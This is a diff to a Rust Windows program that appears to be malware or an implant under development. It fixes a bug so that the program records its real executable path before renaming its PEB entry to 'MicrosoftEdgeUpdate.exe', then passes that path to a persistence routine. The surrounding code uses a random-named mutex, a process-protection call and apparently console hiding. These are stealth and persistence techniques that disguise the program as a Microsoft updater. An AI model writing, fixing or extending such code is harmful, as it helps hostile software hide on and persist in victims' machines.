@@ -29,16 +29,17 @@ fn gen_name() -> String {
 fn main() {
     let persist_name = gen_name();
 
-    // mutex — random name, PCWSTR from raw pointer (not w! macro)
+    // FIX: get REAL exe path BEFORE PEB rename corrupts current_exe()
+    let real_exe_path = std::env::current_exe()
+        .map(|p| p.to_string_lossy().to_string())
+        .unwrap_or_default();
+
+    // mutex
     let mutex_name = format!("Global\\{}", gen_name());
     let wname: Vec<u16> = mutex_name.encode_utf16().chain(std::iter::once(0)).collect();
     unsafe {
         use windows::Win32::System::Threading::{OpenMutexW, CreateMutexW, SYNCHRONIZATION_ACCESS_RIGHTS};
-        if OpenMutexW(
-            SYNCHRONIZATION_ACCESS_RIGHTS(0x00100000),
-            false,
-            PCWSTR(wname.as_ptr()),
-        ).is_ok() {
+        if OpenMutexW(SYNCHRONIZATION_ACCESS_RIGHTS(0x00100000), false, PCWSTR(wname.as_ptr())).is_ok() {
             return;
         }
         if let Ok(h) = CreateMutexW(None, true, PCWSTR(wname.as_ptr())) {
@@ -63,9 +64,11 @@ fn main() {
     }
 
     let _ = core::defense::protect_process();
+    // PEB rename AFTER we've captured real_exe_path
     core::defense::rename_peb("MicrosoftEdgeUpdate.exe");
 
-    features::persist::setup_persistence(&persist_name);
+    // pass REAL path to persistence — not the PEB-corrupted one
+    features::persist::setup_persistence(&persist_name, &real_exe_path);
 
     unsafe {
         use windows::Win32::System::Console::GetConsoleWindow;
